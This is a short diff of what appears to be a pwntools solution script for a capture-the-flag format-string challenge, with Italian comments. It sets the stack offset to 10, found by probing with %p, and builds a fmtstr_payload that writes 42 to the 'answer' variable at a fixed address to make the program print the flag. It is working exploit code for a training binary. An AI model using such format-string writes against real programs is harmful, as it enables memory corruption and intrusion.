@@ -52,11 +52,15 @@ answer_addr = 0x601078
 # )
 
 
+# Scoperto scrivendo AAAA..  e tanti %p %p che mi legge un argomento alla volta nello stack, quando vedrò le mie A (0x414141...) allora conto l'offset
+offset = 10
+
+
 '''
 Io scopro che il mio argomento quando uso il programma finisce nella decima posizione dello 
 , voglio scrivere 42 nell'indirizzo della variabile "answer" per farmi stampare la flag (indirizzo scoperto nel debugger con "p &answer").
 '''
-payload = fmtstr_payload(10, {answer_addr:42})
+payload = fmtstr_payload(offset, {answer_addr:42})
 
 io.sendlineafter(b"your name?\n", payload)
 
